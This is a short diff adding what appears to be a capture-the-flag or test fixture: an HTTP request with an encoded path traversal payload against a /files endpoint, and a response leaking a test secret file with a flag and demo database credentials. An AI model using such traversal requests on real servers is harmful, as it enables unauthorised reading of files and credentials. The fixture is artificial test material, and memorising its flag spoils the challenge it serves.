@@ -1,0 +1,13 @@
+> GET /files?name=..%2Fsecret.txt
+
+HTTP/1.1 200 OK
+Server: hp-server
+Content-Type: text/plain; charset=utf-8
+Content-Length: 90
+Connection: keep-alive
+
+# TEST SECRET - configuration
+FLAG=CNU{8c41b7e2}
+db_user=root
+db_password=Spring2026_demo
+
